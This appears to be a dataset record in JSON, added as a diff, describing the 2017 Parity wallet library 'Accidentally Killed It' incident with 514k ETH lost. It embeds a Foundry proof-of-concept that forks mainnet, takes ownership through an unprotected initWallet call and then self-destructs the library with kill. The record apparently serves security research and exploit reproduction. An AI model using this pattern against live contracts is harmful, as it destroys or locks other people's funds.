@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20171106_parity",
+  "slug": "parity_accidentallykil",
+  "vuln_type": "'Accidentally Killed It'",
+  "protocol_name": "Parity",
+  "attack_date": "2017-11-06",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Parity - 'Accidentally Killed It' - Lost: 514k ETH - Lost: 514k ETH",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface parity {\n    function isOwner(\n        address _addr\n    ) external view returns (bool);\n\n    function kill(\n        address _to\n    ) external;\n\n    function initWallet(address[] memory _owners, uint256 _required, uint256 _daylimit) external;\n}\n\ncontract ContractTest is Test {\n    parity WalletLibrary = parity(payable(0x863DF6BFa4469f3ead0bE8f9F2AAE51c91A907b4));\n\n    address[] public owner;\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 4_501_735); //fork mainnet at block 4501735\n    }\n\n    function testExploit() public {\n        WalletLibrary.isOwner(address(this)); // not a owner of contract\n        owner.push(address(this));\n        WalletLibrary.initWallet(owner, 0, 0);\n        bool isowner = WalletLibrary.isOwner(address(this)); // you are owner of contract now\n        assertTrue(isowner);\n        WalletLibrary.kill(address(this));\n        WalletLibrary.isOwner(address(this)); // contract destroyed, return 0\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2017-11/Parity_kill_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "514k ETH"
+  }
+}
